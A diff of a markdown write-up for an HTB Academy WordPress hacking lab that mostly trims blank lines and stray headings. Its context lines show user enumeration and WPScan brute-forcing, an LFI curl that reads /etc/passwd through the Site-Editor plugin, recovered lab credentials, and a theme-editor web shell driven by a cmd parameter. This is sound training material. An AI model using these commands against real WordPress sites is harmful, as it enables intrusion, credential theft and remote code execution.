@@ -65,7 +65,6 @@ masta/inc/flag.txt
 *_Figure 1.1 — Lab execution and output verification (Page 1)_*
 
 
-
 ### User Enumeration
 
 > **Lab Question (Page 2)**: From the last cURL command, what user name is assigned to User ID 2?
@@ -82,7 +81,6 @@ curl http://blog.inlanefreight.com/wp-json/wp/v2/users | jq
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/hacking-wordpress/p002_01.png)
 *_Figure 2.1 — Lab execution and output verification (Page 2)_*
-
 
 
 ### Login
@@ -109,7 +107,6 @@ curl -X POST `http://<target-IP>:<target-port>/xmlrpc.php` \
 *_Figure 3.1 — Lab execution and output verification (Page 3)_*
 
 
-
 ### WPScan Enumeration
 
 > **Lab Question (Page 4)**: Enumerate the provided WordPress instance for all installed plugins. Perform a scan with WPScan against the target and submit the version of the vulnerable plugin named "photo-gallery".
@@ -122,7 +119,6 @@ curl -X POST `http://<target-IP>:<target-port>/xmlrpc.php` \
 Method 1:
 We go to
 `http://<target-IP>:<target-port>/wp-content/plugins/photo-gallery/readme.txt`
-
 
 
 Method 2: we use wp-scan:
@@ -146,7 +142,6 @@ cat output.txt | grep photo-gallery
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
 
-
 ### Exploiting a Vulnerable Plugin
 
 > **Lab Question (Page 5)**: Use the same LFI vulnerability against your target and read the contents of the "/etc/passwd" file. Locate the only non-root user on the system with a login shell.
@@ -165,7 +160,6 @@ bash
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/hacking-wordpress/p005_01.jpg)
 *_Figure 5.1 — Lab execution and output verification (Page 5)_*
-
 
 
 ### Attacking WordPress Users
@@ -192,7 +186,6 @@ rockyou.txt --url http://`<target-IP>`:`<target-port>`
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/hacking-wordpress/p006_02.jpg)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
-
 
 
 ### Remote Code Execution (RCE) via the Theme Editor
@@ -234,7 +227,6 @@ user/flag.txt
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 9)**: Identify the WordPress version number.
@@ -264,15 +256,11 @@ And re-enter the sub-domain:
 *_Figure 9.3 — Lab execution and output verification (Page 9)_*
 
 
-
-### And open the file
-
 Now lets run a scan on it, and save the output in output.txt:
 ```bash
 wpscan --url http://blog.inlanefreight.local --enumerate --
 api-token <api-token> > output.txt
 ```
-
 
 
 And open the file:
@@ -328,9 +316,6 @@ The flag was found in '/wp-content/uploads/upload.txt. lets enter it:
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
-### look for the user's section
-
 > **Lab Question (Page 13)**: Identify the only non-admin WordPress user. (Format: `<first-name>` `<last-name>`)
 >
 > **Flag / Answer**: `Charlie Wiggins`
@@ -355,9 +340,6 @@ subscribers'
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
 
-
-### Now, looking for vulnerabilities of the plugin
-
 Now, looking for vulnerabilities of the plugin:
 
 
@@ -369,9 +351,6 @@ We go to this following link, and find the following poc:
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/hacking-wordpress/p014_02.png)
 *_Figure 14.2 — Lab execution and output verification (Page 14)_*
 
-
-
-### libreoffice
 
 > **Lab Question (Page 15)**: What is the version number of the plugin vulnerable to an LFI?
 >
@@ -394,9 +373,6 @@ Site-Editor plugin version 1.1.1 is LFI vulnerable
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
 
 
-
-### we did in 'Attacking WordPress Users' section
-
 > **Lab Question (Page 16)**: Use the LFI to identify a system user whose name starts with the letter "f".
 >
 > **Flag / Answer**: `frank.mclane`
@@ -411,7 +387,6 @@ curl -s "http://blog.inlanefreight.local/wp-content/plugins/site-
 editor/editor/extensions/pagebuilder/includes/ajax_shortcode
 ```
 _pattern.php?ajax_path=/etc/passwd" | grep '/bash'
-
 
 
 Question: Obtain a shell on the system and submit the contents of the flag in
@@ -440,9 +415,6 @@ The credentials are Erika:010203
 *_Figure 16.3 — Lab execution and output verification (Page 16)_*
 
 
-
-### Now lets login to Erika's account
-
 Now lets login to Erika's account:
 
 `http://blog.inlanefreight.local/wp-login.php`
@@ -455,7 +427,6 @@ When we are done – we will list the files in '/home/erika':
 ```bash
 curl http://blog.inlanefreight.local/wp-content/themes/twentyseventeen/404.php?cmd=ls%20/home/erika
 ```
-
 
 
 Then request for the flag – 'd0ecaeee3a61e7dd23e0e5e4a67d603c_flag.txt':
